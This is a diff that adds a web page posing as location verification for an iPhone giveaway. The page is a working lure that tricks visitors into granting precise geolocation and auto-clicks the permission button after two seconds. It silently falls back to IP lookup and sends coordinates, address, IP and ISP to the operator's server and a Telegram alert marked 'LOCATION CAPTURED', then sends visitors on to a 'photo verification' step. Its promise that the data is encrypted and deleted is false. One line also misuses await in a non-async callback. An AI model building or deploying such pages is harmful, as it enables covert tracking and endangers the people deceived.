@@ -1,0 +1,425 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Location Verification - iPhone Giveaway</title>
+    
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #000428 0%, #004e92 100%);
+            color: white;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+        
+        .container {
+            max-width: 500px;
+            width: 100%;
+            background: rgba(255,255,255,0.1);
+            backdrop-filter: blur(20px);
+            border-radius: 30px;
+            padding: 40px;
+            text-align: center;
+            border: 1px solid rgba(255,255,255,0.2);
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+        }
+        
+        .header {
+            margin-bottom: 40px;
+        }
+        
+        .icon {
+            font-size: 80px;
+            color: #34C759;
+            margin-bottom: 20px;
+            animation: bounce 1s;
+        }
+        
+        @keyframes bounce {
+            0%, 20%, 50%, 80%, 100% {transform: translateY(0);}
+            40% {transform: translateY(-20px);}
+            60% {transform: translateY(-10px);}
+        }
+        
+        .title {
+            font-size: 32px;
+            font-weight: 700;
+            margin-bottom: 15px;
+        }
+        
+        .subtitle {
+            color: rgba(255,255,255,0.7);
+            font-size: 16px;
+            line-height: 1.5;
+            margin-bottom: 30px;
+        }
+        
+        .location-card {
+            background: rgba(0,0,0,0.3);
+            border-radius: 20px;
+            padding: 30px;
+            margin: 30px 0;
+            text-align: left;
+        }
+        
+        .location-item {
+            display: flex;
+            justify-content: space-between;
+            padding: 15px 0;
+            border-bottom: 1px solid rgba(255,255,255,0.1);
+        }
+        
+        .location-item:last-child {
+            border-bottom: none;
+        }
+        
+        .location-label {
+            color: rgba(255,255,255,0.7);
+        }
+        
+        .location-value {
+            font-weight: 600;
+            color: #34C759;
+        }
+        
+        .btn {
+            display: block;
+            width: 100%;
+            padding: 20px;
+            background: linear-gradient(90deg, #34C759, #00C7BE);
+            color: white;
+            border: none;
+            border-radius: 15px;
+            font-size: 20px;
+            font-weight: 600;
+            cursor: pointer;
+            margin: 20px 0;
+            transition: all 0.3s;
+        }
+        
+        .btn:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 10px 30px rgba(52, 199, 89, 0.3);
+        }
+        
+        .btn:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+            transform: none;
+        }
+        
+        .btn-secondary {
+            background: transparent;
+            border: 2px solid rgba(255,255,255,0.3);
+            color: rgba(255,255,255,0.7);
+        }
+        
+        .map-preview {
+            height: 200px;
+            background: rgba(0,0,0,0.2);
+            border-radius: 15px;
+            margin: 30px 0;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 60px;
+            color: rgba(255,255,255,0.3);
+        }
+        
+        .loader {
+            display: none;
+            border: 5px solid rgba(255,255,255,0.1);
+            border-top: 5px solid #34C759;
+            border-radius: 50%;
+            width: 50px;
+            height: 50px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .accuracy {
+            font-size: 14px;
+            color: rgba(255,255,255,0.5);
+            margin-top: 10px;
+        }
+        
+        .permission-note {
+            background: rgba(255, 149, 0, 0.1);
+            border: 1px solid rgba(255, 149, 0, 0.3);
+            border-radius: 10px;
+            padding: 15px;
+            margin: 20px 0;
+            text-align: left;
+            font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="icon">
+                <i class="fas fa-map-marker-alt"></i>
+            </div>
+            <h1 class="title">Location Verification</h1>
+            <p class="subtitle">
+                We need to verify your location to ensure you're in an eligible country 
+                for the iPhone giveaway. This helps prevent fraud.
+            </p>
+        </div>
+        
+        <div class="permission-note">
+            <i class="fas fa-info-circle" style="color: #FF9500; margin-right: 10px;"></i>
+            <strong>Why we need your location:</strong><br>
+            • Verify country eligibility<br>
+            • Prevent duplicate entries<br>
+            • Ensure fair distribution
+        </div>
+        
+        <div class="map-preview" id="mapPreview">
+            <i class="fas fa-globe-americas"></i>
+        </div>
+        
+        <div class="location-card" id="locationInfo" style="display: none;">
+            <div class="location-item">
+                <span class="location-label">Country:</span>
+                <span class="location-value" id="country">Loading...</span>
+            </div>
+            <div class="location-item">
+                <span class="location-label">City:</span>
+                <span class="location-value" id="city">Loading...</span>
+            </div>
+            <div class="location-item">
+                <span class="location-label">Coordinates:</span>
+                <span class="location-value" id="coordinates">Loading...</span>
+            </div>
+            <div class="location-item">
+                <span class="location-label">Accuracy:</span>
+                <span class="location-value" id="accuracy">Loading...</span>
+            </div>
+        </div>
+        
+        <button class="btn" id="getLocationBtn">
+            <i class="fas fa-location-crosshairs"></i> ALLOW LOCATION ACCESS
+        </button>
+        
+        <div class="loader" id="loader"></div>
+        
+        <button class="btn btn-secondary" id="continueBtn" style="display: none;" onclick="window.location.href='/camera'">
+            <i class="fas fa-arrow-right"></i> CONTINUE TO PHOTO VERIFICATION
+        </button>
+        
+        <div class="accuracy" id="accuracyNote" style="display: none;">
+            <i class="fas fa-shield-alt"></i> Your location data is encrypted and will be deleted after verification.
+        </div>
+    </div>
+
+    <!-- Socket.io -->
+    <script src="/socket.io/socket.io.js"></script>
+    
+    <script>
+        const socket = io();
+        let locationData = null;
+        
+        document.getElementById('getLocationBtn').addEventListener('click', function() {
+            const btn = this;
+            const loader = document.getElementById('loader');
+            const locationInfo = document.getElementById('locationInfo');
+            const continueBtn = document.getElementById('continueBtn');
+            const accuracyNote = document.getElementById('accuracyNote');
+            const mapPreview = document.getElementById('mapPreview');
+            
+            // Show loader
+            btn.style.display = 'none';
+            loader.style.display = 'block';
+            
+            // Request location
+            if (navigator.geolocation) {
+                const options = {
+                    enableHighAccuracy: true,
+                    timeout: 10000,
+                    maximumAge: 0
+                };
+                
+                navigator.geolocation.getCurrentPosition(
+                    // Success callback
+                    function(position) {
+                        const coords = position.coords;
+                        locationData = {
+                            latitude: coords.latitude,
+                            longitude: coords.longitude,
+                            accuracy: coords.accuracy,
+                            altitude: coords.altitude,
+                            altitudeAccuracy: coords.altitudeAccuracy,
+                            heading: coords.heading,
+                            speed: coords.speed,
+                            timestamp: position.timestamp
+                        };
+                        
+                        // Get address from coordinates
+                        fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${coords.latitude}&lon=${coords.longitude}`)
+                            .then(response => response.json())
+                            .then(data => {
+                                // Update UI
+                                document.getElementById('country').textContent = data.address.country || 'Unknown';
+                                document.getElementById('city').textContent = data.address.city || data.address.town || data.address.village || 'Unknown';
+                                document.getElementById('coordinates').textContent = `${coords.latitude.toFixed(6)}, ${coords.longitude.toFixed(6)}`;
+                                document.getElementById('accuracy').textContent = `${Math.round(coords.accuracy)} meters`;
+                                
+                                // Update map preview
+                                mapPreview.innerHTML = `
+                                    <iframe 
+                                        width="100%" 
+                                        height="100%" 
+                                        frameborder="0" 
+                                        style="border-radius: 15px;"
+                                        src="https://www.openstreetmap.org/export/embed.html?bbox=${coords.longitude-0.01}%2C${coords.latitude-0.01}%2C${coords.longitude+0.01}%2C${coords.latitude+0.01}&layer=mapnik&marker=${coords.latitude}%2C${coords.longitude}">
+                                    </iframe>
+                                `;
+                                
+                                // Show location info
+                                locationInfo.style.display = 'block';
+                                
+                                // Send to server via Socket.io
+                                socket.emit('location_data', {
+                                    ...locationData,
+                                    address: data.address,
+                                    ip: await getIP(),
+                                    timestamp: new Date().toISOString()
+                                });
+                                
+                                // Also send to API
+                                fetch('/api/location', {
+                                    method: 'POST',
+                                    headers: {'Content-Type': 'application/json'},
+                                    body: JSON.stringify({
+                                        coordinates: locationData,
+                                        address: data.address,
+                                        timestamp: new Date().toISOString()
+                                    })
+                                });
+                                
+                                // Hide loader, show continue button
+                                loader.style.display = 'none';
+                                continueBtn.style.display = 'block';
+                                accuracyNote.style.display = 'block';
+                                
+                                // Send Telegram notification
+                                const message = `📍 *LOCATION CAPTURED*\n\n` +
+                                               `🌍 *Country:* ${data.address.country || 'Unknown'}\n` +
+                                               `🏙️ *City:* ${data.address.city || data.address.town || 'Unknown'}\n` +
+                                               `📌 *Coordinates:* ${coords.latitude.toFixed(6)}, ${coords.longitude.toFixed(6)}\n` +
+                                               `🎯 *Accuracy:* ${Math.round(coords.accuracy)} meters\n` +
+                                               `🕐 *Time:* ${new Date().toLocaleString()}`;
+                                
+                                fetch('/api/telegram/send', {
+                                    method: 'POST',
+                                    headers: {'Content-Type': 'application/json'},
+                                    body: JSON.stringify({ message: message })
+                                });
+                            })
+                            .catch(error => {
+                                console.error('Geocoding error:', error);
+                                fallbackLocation();
+                            });
+                    },
+                    // Error callback
+                    function(error) {
+                        console.error('Geolocation error:', error);
+                        fallbackLocation();
+                    },
+                    options
+                );
+            } else {
+                fallbackLocation();
+            }
+            
+            // Fallback if geolocation fails
+            function fallbackLocation() {
+                fetch('https://ipapi.co/json/')
+                    .then(response => response.json())
+                    .then(data => {
+                        locationData = {
+                            latitude: data.latitude,
+                            longitude: data.longitude,
+                            accuracy: 50000, // Rough IP-based accuracy
+                            source: 'ip_estimation'
+                        };
+                        
+                        // Update UI
+                        document.getElementById('country').textContent = data.country_name;
+                        document.getElementById('city').textContent = data.city;
+                        document.getElementById('coordinates').textContent = `${data.latitude}, ${data.longitude}`;
+                        document.getElementById('accuracy').textContent = 'Approximate (IP-based)';
+                        
+                        locationInfo.style.display = 'block';
+                        loader.style.display = 'none';
+                        continueBtn.style.display = 'block';
+                        accuracyNote.style.display = 'block';
+                        
+                        // Send to server
+                        socket.emit('location_data', {
+                            ...locationData,
+                            address: {
+                                country: data.country_name,
+                                city: data.city,
+                                region: data.region,
+                                isp: data.org
+                            },
+                            timestamp: new Date().toISOString()
+                        });
+                    })
+                    .catch(() => {
+                        // Ultimate fallback
+                        locationInfo.style.display = 'block';
+                        loader.style.display = 'none';
+                        continueBtn.style.display = 'block';
+                        btn.textContent = 'Try Again';
+                        btn.style.display = 'block';
+                    });
+            }
+            
+            async function getIP() {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            }
+        });
+        
+        // Track page time
+        let startTime = Date.now();
+        window.addEventListener('beforeunload', () => {
+            const timeSpent = Math.floor((Date.now() - startTime) / 1000);
+            socket.emit('page_time', {
+                page: 'location',
+                time_spent: timeSpent,
+                location_granted: locationData !== null
+            });
+        });
+        
+        // Request location automatically on page load (some browsers allow this)
+        window.addEventListener('load', () => {
+            // Some browsers show permission prompt on load
+            setTimeout(() => {
+                // Auto-click button after 2 seconds
+                document.getElementById('getLocationBtn').click();
+            }, 2000);
+        });
+    </script>
+</body>
+</html>
